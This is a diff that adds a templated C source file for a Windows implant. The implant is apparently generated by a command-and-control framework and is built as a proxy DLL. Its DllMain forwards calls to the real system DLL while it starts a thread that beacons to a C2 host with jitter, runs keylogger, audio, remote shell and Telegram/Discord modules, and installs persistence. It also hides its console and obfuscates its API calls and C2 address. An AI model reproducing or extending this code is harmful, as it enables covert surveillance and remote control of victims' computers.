@@ -1,0 +1,209 @@
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+#pragma comment(lib, "ws2_32.lib")
+
+#include "c2_exfil.h"
+#include "hotpatch.h"
+#include "str_crypt.h"
+#include "covirt_stub.h"
+
+{% for mod in config.capabilities %}
+#include "mod_{{ mod.name }}.h"
+{% endfor %}
+#include "c2_cmd.h"
+
+{% if config.obfuscation.api_hashing and target_os == "windows" %}
+#define API_HASH_DEFINE_STORAGE
+#include "api_hash.h"
+{% endif %}
+
+#define C2_PORT {{ config.c2_port }}
+
+#define SLEEP_MS {{ config.sleep_interval }}
+#define JITTER   {{ config.jitter_percent }}
+
+static HMODULE hRealDll = NULL;
+
+{% for func in proxy_exports %}
+FARPROC p_{{ func }} = NULL;
+{% endfor %}
+
+{% for func in proxy_exports %}
+{% if target_arch == "x64" %}
+__asm__(
+    ".section .text\n"
+    ".global {{ func }}\n"
+    "{{ func }}:\n"
+    "  jmp *p_{{ func }}(%rip)\n"
+);
+{% else %}
+__asm__(
+    ".section .text\n"
+    ".global _{{ func }}\n"
+    "_{{ func }}:\n"
+    "  jmp *_p_{{ func }}\n"
+);
+{% endif %}
+{% endfor %}
+
+static void proxy_load_real(void) {
+    char path[MAX_PATH];
+    GetSystemDirectoryA(path, MAX_PATH);
+    lstrcatA(path, "\\{{ proxy_dll_name }}");
+    hRealDll = LoadLibraryA(path);
+    if (!hRealDll) return;
+{% for func in proxy_exports %}
+    p_{{ func }} = GetProcAddress(hRealDll, "{{ func }}");
+{% endfor %}
+}
+
+static void implant_sleep(int ms) {
+{% set _evasion_sleep_obf = [] %}
+{% for mod in config.capabilities %}
+{% if mod.name == "evasion" and ("sleep_obf" in mod.techniques or mod.techniques is not defined) %}
+{% set _ = _evasion_sleep_obf.append(1) %}
+{% endif %}
+{% endfor %}
+{% if _evasion_sleep_obf %}
+
+    mod_evasion_sleep((DWORD)ms);
+{% else %}
+    Sleep(ms);
+{% endif %}
+}
+
+{% set bg_modules = [] %}
+{% for mod in config.capabilities %}
+{% if mod.name in ["keylogger", "audio", "shell", "telegram", "discord"] %}
+{% set _ = bg_modules.append(mod) %}
+{% endif %}
+{% endfor %}
+
+typedef struct {
+    const char *host;
+    int port;
+} ThreadArgs;
+
+static DWORD WINAPI thread_cmd_poll(LPVOID param) {
+    (void)param;
+    while (1) { exfil_poll_cmd(); Sleep(100); }
+    return 0;
+}
+
+{% for mod in bg_modules %}
+{% if mod.name == "telegram" or mod.name == "discord" %}
+{% set thread_sleep_ms = (mod.poll_interval | default(3)) * 1000 %}
+{% else %}
+{% set thread_sleep_ms = mod.poll_ms | default(50) %}
+{% endif %}
+static DWORD WINAPI thread_{{ mod.name }}(LPVOID param) {
+    ThreadArgs *a = (ThreadArgs *)param;
+    while (1) {
+        mod_{{ mod.name }}_tick(a->host, a->port);
+        Sleep({{ thread_sleep_ms }});
+    }
+    return 0;
+}
+{% endfor %}
+
+static ThreadArgs g_thread_args;
+
+static void start_background_threads(const char *host, int port) {
+    g_thread_args.host = host;
+    g_thread_args.port = port;
+    CreateThread(NULL, 0, thread_cmd_poll, NULL, 0, NULL);
+{% for mod in bg_modules %}
+    CreateThread(NULL, 0, thread_{{ mod.name }}, &g_thread_args, 0, NULL);
+{% endfor %}
+}
+
+static int implant_init(void) {
+    hp_init();
+    WSADATA wsa;
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return -1;
+    srand((unsigned int)time(NULL));
+
+{% for mod in config.capabilities %}
+    if (mod_{{ mod.name }}_init() != 0) return -1;
+{% endfor %}
+
+    return 0;
+}
+
+static void implant_cleanup(void) {
+{% for mod in config.capabilities %}
+    mod_{{ mod.name }}_cleanup();
+{% endfor %}
+    WSACleanup();
+}
+
+static DWORD WINAPI implant_main(LPVOID param) {
+    (void)param;
+
+{% if config.execution.hidden %}
+    FreeConsole();
+{% endif %}
+
+    if (implant_init() != 0) return 1;
+
+{% if config.obfuscation.api_hashing and target_os == "windows" %}
+    api_hash_init();
+{% endif %}
+
+{% for mod in config.capabilities %}
+{% if mod.name == "persistence" %}
+    mod_persistence_install();
+{% endif %}
+{% endfor %}
+
+    const char *host = NULL;
+    int port = 0;
+    __covirt_vm_start();
+    host = (const char *)g_hp.c2_host;
+    port = g_hp.c2_port;
+    __covirt_vm_end();
+
+    start_background_threads(host, port);
+
+    while (1) {
+        c2_cmd_dispatch(host, port);
+
+{% for mod in config.capabilities %}
+{% if mod.name not in ["keylogger", "audio", "shell", "telegram", "discord"] %}
+        mod_{{ mod.name }}_tick(host, port);
+{% endif %}
+{% endfor %}
+
+        {
+            int jitter_ms = (SLEEP_MS * JITTER) / 100;
+            int actual = SLEEP_MS;
+            if (jitter_ms > 0)
+                actual += (rand() % (jitter_ms * 2 + 1)) - jitter_ms;
+            implant_sleep(actual);
+        }
+
+    }
+
+    implant_cleanup();
+    return 0;
+}
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
+    (void)lpReserved;
+    if (reason == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(hModule);
+
+        proxy_load_real();
+
+        CreateThread(NULL, 0, implant_main, NULL, 0, NULL);
+    } else if (reason == DLL_PROCESS_DETACH) {
+        implant_cleanup();
+        if (hRealDll) FreeLibrary(hRealDll);
+    }
+    return TRUE;
+}
